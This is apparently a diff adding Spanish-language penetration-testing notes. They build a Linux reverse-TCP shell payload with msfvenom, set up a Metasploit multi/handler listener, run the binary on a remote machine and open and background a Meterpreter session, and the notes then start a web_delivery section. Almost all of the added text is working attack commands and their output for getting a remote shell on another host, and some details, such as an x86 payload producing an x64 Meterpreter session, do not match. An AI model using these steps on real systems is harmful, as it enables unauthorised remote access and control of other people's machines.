@@ -1,3 +1,54 @@
+# Creando un payload con msfvenom:
+
+Creamos un payload :
+
+	root@kali:/tmp# msfvenom -p linux/x86/shell/reverse_tcp -f elf \
+	>   --platform linux -a x86 -e generic/none LHOST=172.31.255.129 LPORT=5555 \
+	>  '/tmp/linux-shell-staged-reverse-tcp-5555.elf'
+	Found 1 compatible encoders
+	Attempting to encode payload with 1 iterations of generic/none
+	generic/none succeeded with size 123 (iteration=0)
+	generic/none chosen with final size 123
+	Payload size: 123 bytes
+	Final size of elf file: 207 bytes
+
+Ponemos a escuchar metasploit:
+
+	msf exploit(multi/handler) > set payload linux/x86/shell/reverse_tcp
+	payload => linux/x86/shell/reverse_tcp
+	msf exploit(multi/handler) > 
+	msf exploit(multi/handler) > set LHOST 172.31.255.129
+	LHOST => 172.31.255.129
+	msf exploit(multi/handler) > set LPORT 5555
+	exploit
+
+Lo ejecutamos en la maquina remota y veremos aparecer la nueva sesión:
+
+	$ ./tcp5555.elf
+
+Kali:
+	[*] Sending stage (861348 bytes) to 172.31.255.115
+	[*] Meterpreter session 2 opened (172.31.255.129:5555 -> 172.31.255.115:42798) at 2019-04-08 22:12:57 +0200
+
+
+Lo dejamos en background:
+
+	meterpreter > background
+	[*] Backgrounding session 2...
+
+Enrutamos el trafico hacia la sesion 2:
+
+	msf exploit(multi/handler) > sessions
+
+	Active sessions
+	===============
+
+	  Id  Name  Type                   Information                                    Connection
+	  --  ----  ----                   -----------                                    ----------
+	  2         meterpreter x64/linux  uid=33, gid=33, euid=33, egid=33 @ 172.18.0.3  172.31.255.129:5555 -> 172.31.255.115:42798 (172.18.0.3)
+
+# web_delivery
+
 Máquina atacante:
 
 	msf > use exploit/multi/script/web_delivery
